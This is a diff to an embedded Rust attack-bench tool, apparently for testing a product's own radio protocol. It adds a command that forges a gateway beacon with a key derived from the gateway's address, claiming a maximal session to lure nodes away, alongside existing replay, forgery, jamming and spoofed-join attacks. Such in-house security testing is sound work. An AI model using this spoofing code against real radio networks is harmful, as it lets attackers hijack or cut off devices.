@@ -15,6 +15,8 @@
 //! - `rogue join 0x...`: pairing requests in the name of another node.
 //! - `rogue ack on|off`: answer every confirmed frame heard with acknowledgements made up from
 //!   its header.
+//! - `rogue beacon 0x...`: one hop beacon (US 915) in the name of that gateway, on the channel where
+//!   nodes look for it, of the highest session there is. Its key comes from the address.
 //!
 //! It keeps the band's duty cycle like every sender: an attack past the budget stops and says so.
 //! Only for a bench of your own.
@@ -31,7 +33,7 @@ use log::{error, info, warn};
 use tower::radio::ccm::{Ccm, TAG_LEN};
 use tower::radio::duty::{DutyGovernor, frame_toa_ms};
 use tower::radio::frame::{FORMAT, FrameType, HDR_LEN, Header, MAX_FRAME, flags, seal_frame};
-use tower::radio::net::JOIN_FRAME_KEY;
+use tower::radio::net::{ADDR_BROADCAST, JOIN_FRAME_KEY, gateway_network_key};
 use tower::radio::{RadioError, RfConfig, Spirit1, config};
 use tower::shell::{Args, Ctx, Entry, Outcome, R_BAD_ARG, R_OK};
 use tower::{app, board, board::Board};
@@ -45,6 +47,7 @@ enum Order {
     Noise,
     Join(u32),
     Ack(bool),
+    Beacon(u32),
 }
 
 /// From the shell's handler to the task that owns the radio. In a queue: an `ack off` replaced by the
@@ -61,12 +64,13 @@ fn order(order: Order) -> Outcome {
     })
 }
 
-fn cmd_join(ctx: &mut Ctx<'_>, args: &[&str]) -> Outcome {
+/// An attack in the name of the board with the address given.
+fn cmd_as(ctx: &mut Ctx<'_>, args: &[&str], attack: fn(u32) -> Order) -> Outcome {
     let addr = args.first().and_then(|a| a.strip_prefix("0x"));
     match addr.and_then(|a| u32::from_str_radix(a, 16).ok()) {
-        Some(addr) => order(Order::Join(addr)),
+        Some(addr) => order(attack(addr)),
         None => {
-            let _ = write!(ctx, "usage: rogue join 0x<address>");
+            let _ = write!(ctx, "an address is missing: 0x...");
             Outcome::code(R_BAD_ARG)
         }
     }
@@ -90,8 +94,9 @@ static COMMANDS: &[Entry] = &[Entry::menu(
         Entry::cmd("replay", Args::None, |_, _| order(Order::Replay)),
         Entry::cmd("forge", Args::None, |_, _| order(Order::Forge)),
         Entry::cmd("noise", Args::None, |_, _| order(Order::Noise)),
-        Entry::cmd("join", Args::None, cmd_join),
+        Entry::cmd("join", Args::None, |ctx, args| cmd_as(ctx, args, Order::Join)),
         Entry::cmd("ack", Args::Values(&["on", "off"]), cmd_ack),
+        Entry::cmd("beacon", Args::None, |ctx, args| cmd_as(ctx, args, Order::Beacon)),
     ],
 )];
 
@@ -305,6 +310,35 @@ impl Rogue {
         self.report("join");
     }
 
+    /// One beacon as `gateway` would send it on the rendezvous channel, far ahead of any real one.
+    async fn beacon(&mut self, gateway: u32) {
+        self.begin();
+        // The session, the hop cycle, the slot in it (`tower::radio::net`, `BEACON_PL_LEN`).
+        let mut payload = [0u8; 9];
+        payload[..4].copy_from_slice(&u32::MAX.to_le_bytes());
+        payload[4..8].copy_from_slice(&1_000_000u32.to_le_bytes());
+        let header = Header {
+            frame_type: FrameType::Beacon,
+            flags: 0,
+            src: gateway,
+            dest: ADDR_BROADCAST,
+            counter: self.random.next(),
+            bulk_index: None,
+        };
+        let (key, mut out) = (gateway_network_key(gateway), [0u8; MAX_FRAME]);
+        let carrier = config::fhss_freq_hz(config::FHSS_RENDEZVOUS_CH);
+        if let Ok(len) = seal_frame(&mut self.ccm, &key, &header, &payload, &mut out)
+            && config::set_freq_hz(&mut self.radio, carrier).await.is_ok()
+        {
+            self.send(&out[..len]).await;
+        }
+        // Back to where the other attacks are.
+        if let Err(e) = config::apply(&mut self.radio, &HOME).await {
+            warn!(target: "rogue", "radio: {e}");
+        }
+        self.report("beacon");
+    }
+
     /// Three acknowledgements of `heard` under a key of our own, one after another: the first is on
     /// the air before the real one could be.
     async fn acknowledge(&mut self, heard: &Header) {
@@ -330,6 +364,12 @@ impl Rogue {
     }
 }
 
+/// Where the rogue listens and attacks: the products' channel on EU 868.
+const HOME: RfConfig = RfConfig {
+    band: config::Band::DEFAULT,
+    channel: 0,
+};
+
 async fn run(b: Board) {
     let mut radio = Spirit1::new(
         b.radio_spi,
@@ -340,14 +380,10 @@ async fn run(b: Board) {
         b.radio_sdn,
         b.radio_irq,
     );
-    let cfg = RfConfig {
-        band: config::Band::DEFAULT,
-        channel: 0,
-    };
     let ready = async {
         radio.exit_shutdown().await?;
         radio.read_device_id()?;
-        config::apply(&mut radio, &cfg).await
+        config::apply(&mut radio, &HOME).await
     };
     if let Err(e) = ready.await {
         error!(target: "rogue", "radio init failed: {e}");
@@ -380,6 +416,7 @@ async fn run(b: Board) {
                 Order::Forge => rogue.forge(&heard[..kept]).await,
                 Order::Noise => rogue.noise(&heard[..kept]).await,
                 Order::Join(addr) => rogue.join(addr).await,
+                Order::Beacon(addr) => rogue.beacon(addr).await,
                 Order::Ack(on) => {
                     answering = on;
                     info!(target: "rogue", "forged acknowledgements {}", if on { "on" } else { "off" });
